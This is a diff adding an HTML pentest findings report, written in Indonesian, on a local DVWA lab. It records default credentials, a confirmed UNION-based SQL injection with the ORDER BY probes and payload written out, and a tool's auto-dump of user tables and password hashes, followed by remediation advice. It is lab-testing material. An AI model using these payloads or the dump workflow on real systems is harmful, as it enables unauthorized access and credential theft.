@@ -1,0 +1,145 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>PSQLI-MAX 5 — Findings DVWA (Public / Sanitized)</title>
+<style>
+  :root{
+    --bg:#0b0f14; --panel:#111820; --line:#1f2b36; --text:#e6edf3; --muted:#8b9bab;
+    --cyan:#58d6ff; --green:#3fb950; --red:#f85149; --yellow:#d29922;
+  }
+  *{box-sizing:border-box}
+  body{
+    margin:0; color:var(--text); font:15px/1.55 ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;
+    background:radial-gradient(900px 500px at 15% -10%,rgba(88,214,255,.10),transparent 60%),var(--bg);
+  }
+  .wrap{max-width:1080px; margin:0 auto; padding:32px 20px 64px}
+  header{border:1px solid var(--line); background:linear-gradient(180deg,rgba(88,214,255,.07),rgba(17,24,32,.4)); border-radius:16px; padding:26px 24px; margin-bottom:20px}
+  .badge{display:inline-block; font-size:11px; letter-spacing:.12em; color:#0b0f14; background:var(--yellow); padding:4px 9px; border-radius:999px; font-weight:700}
+  h1{font-size:27px; margin:14px 0 6px}
+  h2{font-size:19px; margin:32px 0 10px; border-bottom:1px solid var(--line); padding-bottom:6px}
+  p{margin:8px 0}
+  code{background:#0a0f14; border:1px solid var(--line); border-radius:6px; padding:1px 5px; color:#9fe8ff; font-size:13.5px}
+  .sub,.meta{color:var(--muted); margin:4px 0; font-size:13px}
+  .verdict{border:1px solid #6b4a12; background:linear-gradient(90deg,rgba(210,153,34,.14),rgba(11,15,20,.6)); border-radius:14px; padding:16px 18px; margin:18px 0}
+  .verdict strong{color:var(--yellow)}
+  .danger{border-left:3px solid var(--red); background:rgba(248,81,73,.07); padding:10px 14px; border-radius:0 10px 10px 0; margin:12px 0; color:#f0b7b4}
+  .note{border-left:3px solid var(--cyan); background:rgba(88,214,255,.06); padding:10px 14px; border-radius:0 10px 10px 0; margin:12px 0; color:#c9d6e2}
+  table{width:100%; border-collapse:collapse; margin:12px 0 18px; font-size:13.5px}
+  th,td{border:1px solid var(--line); padding:10px 12px; text-align:left; vertical-align:top}
+  th{background:#0d141b; color:#fff; font-size:12px; letter-spacing:.06em; text-transform:uppercase}
+  tr:nth-child(even) td{background:rgba(255,255,255,.015)}
+  .sev{display:inline-block; padding:2px 8px; border-radius:999px; font-size:11px; font-weight:700}
+  .crit{background:rgba(248,81,73,.16); color:#ffb3ae; border:1px solid #7d2b26}
+  .high{background:rgba(210,153,34,.14); color:#f0c46a; border:1px solid #6b4a12}
+  .ok{background:rgba(63,185,80,.14); color:#a5e0a8; border:1px solid #2c5a33}
+  .info{background:rgba(88,214,255,.12); color:#9fe8ff; border:1px solid #24566b}
+  pre{background:#070b0f; border:1px solid var(--line); border-radius:12px; padding:14px 16px; overflow:auto; margin:12px 0; color:#c9d6e2; font-size:13px; line-height:1.45}
+  .ok{color:var(--green); font-weight:700}
+  .warn{color:var(--yellow); font-weight:700}
+  footer{margin-top:40px; border-top:1px solid var(--line); padding-top:16px; color:var(--muted); font-size:12.5px}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <header>
+    <span class="badge">PUBLIC REPORT / SENSITIVE DATA REDACTED</span>
+    <h1>PSQLI-MAX 5 — Findings DVWA</h1>
+    <p class="sub">Target: <code>http://localhost:8081</code> • DVWA v1.10 • Docker <code>dvwa</code> • security=low</p>
+    <p class="meta">Tanggal: 08 Desember 2026 • Tools: psqli-max 5 + patch auto dump • Recode: iamsky • File: <code>reports/index.html</code></p>
+  </header>
+
+  <div class="verdict">
+    <strong>VERDICT: TARGET VULNERABLE — PATCH AUTO DUMP BERHASIL</strong>
+    <p>DVWA localhost memang rentan: ada <strong>default credentials</strong> dan <strong>SQL Injection UNION</strong> pada parameter <code>id</code>. Patch psqli-max 5 (08 Des 2026) sekarang bisa <strong>auto dump</strong> setelah order-by ketemu: database/user, tabel, kolom, dan data users. Kredensial dan hash password disensor di laporan publik ini.</p>
+  </div>
+
+  <h2>Ringkasan Findings</h2>
+  <table>
+    <thead><tr><th style="width:6%">No</th><th style="width:28%">Temuan</th><th style="width:14%">Severity</th><th style="width:18%">Status</th><th>Catatan</th></tr></thead>
+    <tbody>
+      <tr>
+        <td>1</td>
+        <td>Default credentials DVWA: user <code>admin</code> / password <code>[REDACTED]</code></td>
+        <td><span class="sev high">HIGH</span></td>
+        <td><span class="warn">FOUND</span></td>
+        <td>Login berhasil dengan kredensial default DVWA. Password disensor.</td>
+      </tr>
+      <tr>
+        <td>2</td>
+        <td>SQL Injection UNION pada parameter <code>id</code> di <code>/vulnerabilities/sqli/</code></td>
+        <td><span class="sev crit">CRITICAL</span></td>
+        <td><span class="ok">CONFIRMED</span></td>
+        <td>2 kolom. <code>-1' UNION SELECT user(),database()-- -</code> → <code>app@localhost</code> / <code>dvwa</code>.</td>
+      </tr>
+      <tr>
+        <td>3</td>
+        <td>Patch psqli-max 5 — auto dump otomatis</td>
+        <td><span class="sev info">INFO</span></td>
+        <td><span class="ok">FIXED / WORKING</span></td>
+        <td>Setelah order-by 2 kolom, tool mengambil database/user, tabel, kolom users, dan data users. Hash disensor.</td>
+      </tr>
+    </tbody>
+  </table>
+
+  <h2>Detail Temuan</h2>
+  <h3>1. Default credentials</h3>
+  <p>Akun <code>admin</code> dengan password default DVWA berhasil login. Password disensor di laporan publik. Ini temuan kebocoran konfigurasi, bukan SQLi pada halaman login.</p>
+
+  <h3>2. SQL Injection UNION</h3>
+  <pre>
+Bukti jumlah kolom:
+1' ORDER BY 1-- -     → berhasil
+1' ORDER BY 2-- -     → berhasil
+1' ORDER BY 3-- -     → Unknown column '3' in 'order clause'
+
+Bukti UNION:
+-1' UNION SELECT user(),database()-- -
+First name: app@localhost
+Surname:  dvwa
+</pre>
+  <p>Parameter <code>id</code> di <code>/vulnerabilities/sqli/</code> rentan karena query tidak memakai prepared statement.</p>
+
+  <h3>3. Patch psqli-max 5 — Auto Dump</h3>
+  <p>Patch menambahkan fungsi <code>autodump()</code> yang otomatis dijalankan setelah order-by ketemu:</p>
+  <ul>
+    <li>Mengambil <code>database()</code> dan <code>user()</code>.</li>
+    <li>Mengambil daftar tabel dari <code>information_schema.tables</code>.</li>
+    <li>Mengambil kolom tabel <code>users</code> dari <code>information_schema.columns</code>.</li>
+    <li>Mengambil data <code>user</code> + <code>password</code> dari tabel <code>users</code>.</li>
+    <li>Menyimpan hasil ke <code>output/&lt;host&gt;/autodump.txt</code> dan <code>output/&lt;host&gt;/dump-users.txt</code>.</li>
+  </ul>
+  <p>Tool juga mendukung <code>PSQLI_COOKIE</code> untuk target yang butuh login, dan memperbaiki URL multi-parameter sehingga payload nempel di parameter <code>id</code>, bukan <code>Submit</code>.</p>
+
+  <h2>Reproduksi (local lab)</h2>
+  <pre>
+export PSQLI_COOKIE="PHPSESSID=...; security=low"
+./psqli.sh
+# pilih 1 (single site injection)
+# masukkan:
+# http://localhost:8081/vulnerabilities/sqli/?id=1&Submit=Submit
+
+# Manual:
+# -1' UNION SELECT user(),database()-- -
+</pre>
+  <p>Tool akan memindahkan <code>id</code> ke akhir URL otomatis, mendeteksi 2 kolom, lalu menjalankan auto dump. Hasil penuh ada di <code>output/&lt;host&gt;/autodump.txt</code> (lokus).</p>
+
+  <h2>Remediasi</h2>
+  <ul>
+    <li>Ganti kredensial default DVWA dan jangan expose ke internet.</li>
+    <li>Gunakan prepared statement / parameterized query.</li>
+    <li>Naikkan DVWA security level ke high/impossible untuk modul SQLi.</li>
+    <li>Simpan <code>dump-users.txt</code> lokal; jangan di-commit karena berisi hash password.</li>
+    <li>Perbarui psqli-max ke versi dengan patch auto dump ini.</li>
+  </ul>
+
+  <div class="danger"><strong>Disclaimer:</strong> laporan publik ini hasil testing pada DVWA lokal di laptop sendiri (DVWA memang sengaja rentan). Jangan gunakan terhadap sistem tanpa izin tertulis. Data sensitif (password, hash, session) sengaja disensor.</div>
+
+  <footer>
+    <p>PSQLI-MAX 5 • Public findings • 08 Desember 2026 • Recode: iamsky</p>
+    <p>Laporan lokal sensitif: <code>reports/dvwa-index.html</code> — tidak di-commit.</p>
+  </footer>
+</div>
+</body>
+</html>
